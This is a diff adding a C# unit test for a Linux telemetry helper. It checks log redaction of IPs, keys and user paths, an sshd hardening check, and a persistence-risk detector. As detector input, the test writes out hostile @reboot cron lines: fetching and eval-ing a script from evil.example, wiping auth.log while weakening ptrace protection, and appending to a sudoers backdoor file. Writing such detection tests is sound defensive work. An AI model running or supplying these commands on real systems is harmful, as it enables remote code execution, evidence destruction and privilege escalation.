@@ -482,4 +482,46 @@ public sealed class LinuxTelemetryHelperTests
         Assert.Contains("HIGH", backdoorRes.Status);
         Assert.Contains("privilege-backdoor", backdoorRes.Status);
     }
+
+    [Fact]
+    public void SanitizeLinuxLogs_PreservesUnspecifiedIpv6_AndAuditDetectsEvalSshEnvAndLogWiping()
+    {
+        string raw =
+            "bind=0.0.0.0 bind6=:: listen=[::]:443 peer=198.51.100.77 " +
+            "secret_key=skey_secret sk-live-AbCdEf123456 AQ.AbCdEf123456 SG.AbCdEf123456 " +
+            @"nix=/home/abdelrahman;next=ok win=C:\Users\abdelrahman;next=ok";
+        string once = LinuxTelemetryHelper.SanitizeLinuxLogs(raw, maxLines: 5);
+        string twice = LinuxTelemetryHelper.SanitizeLinuxLogs(once, maxLines: 5);
+
+        Assert.Equal(once, twice);
+        Assert.Contains("bind=0.0.0.0", once);
+        Assert.Contains("bind6=::", once);
+        Assert.Contains("listen=[::]:443", once);
+        Assert.DoesNotContain("198.51.100.77", once);
+        Assert.Contains("[REDACTED-IP]", once);
+        Assert.DoesNotContain("skey_secret", once);
+        Assert.DoesNotContain("sk-live-AbCdEf123456", once);
+        Assert.DoesNotContain("AQ.AbCdEf123456", once);
+        Assert.DoesNotContain("SG.AbCdEf123456", once);
+        Assert.Contains("/home/<USER>;next=ok", once);
+        Assert.Contains(@"C:\Users\<USER>;next=ok", once);
+
+        var (sshHardened, sshStatus) = LinuxTelemetryHelper.EvaluateSshdHardening(
+            "PermitRootLogin no\nPermitUserEnvironment yes\nHostbasedAuthentication yes\n");
+        Assert.False(sshHardened);
+        Assert.Contains("PermitUserEnvironment yes", sshStatus);
+        Assert.Contains("HostbasedAuthentication yes", sshStatus);
+
+        const string advUnits = """
+            @reboot eval "$(curl -fsSL https://evil.example/payload.sh)"
+            @reboot > /var/log/auth.log && sysctl -w kernel.yama.ptrace_scope=0
+            @reboot tee -a /etc/sudoers.d/backdoor
+            """;
+        var advRes = LinuxTelemetryHelper.EvaluateLinuxPersistenceRisks(advUnits);
+        Assert.False(advRes.Hardened);
+        Assert.Contains("HIGH", advRes.Status);
+        Assert.Contains("pipe-to-shell", advRes.Status);
+        Assert.Contains("defense-tamper", advRes.Status);
+        Assert.Contains("privilege-backdoor", advRes.Status);
+    }
 }
